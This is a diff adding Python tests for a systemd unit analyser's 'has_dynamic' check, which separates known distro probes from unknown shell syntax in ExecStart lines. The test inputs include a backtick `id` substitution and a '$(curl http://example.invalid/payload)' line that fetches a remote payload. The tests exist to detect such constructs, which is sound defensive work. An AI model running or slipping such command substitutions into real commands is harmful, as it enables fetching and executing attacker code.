@@ -762,3 +762,22 @@ def test_systemd_normal_exec_is_not_privileged() -> None:
         ref["path"] == "/opt/demo/app" and not ref["privileged"]
         for ref in record["path_refs"]
     )
+def test_systemd_has_dynamic_strips_known_distro_probes() -> None:
+    has_dynamic = _systemd_namespace()["has_dynamic"]
+
+    for fragment in (
+        "$(basename $(cat /etc/X11/default-display-manager 2>/dev/null))",
+        "$(cat /etc/X11/default-display-manager 2>/dev/null)",
+        "$(id -u)",
+        "$(id -g)",
+    ):
+        assert not has_dynamic("/usr/bin/demo " + fragment)
+
+
+def test_systemd_has_dynamic_keeps_unknown_shell_syntax_dynamic() -> None:
+    has_dynamic = _systemd_namespace()["has_dynamic"]
+
+    assert has_dynamic("/usr/bin/demo $UNKNOWN")
+    assert has_dynamic("/usr/bin/demo %i")
+    assert has_dynamic("`id`")
+    assert has_dynamic("$(curl http://example.invalid/payload)")
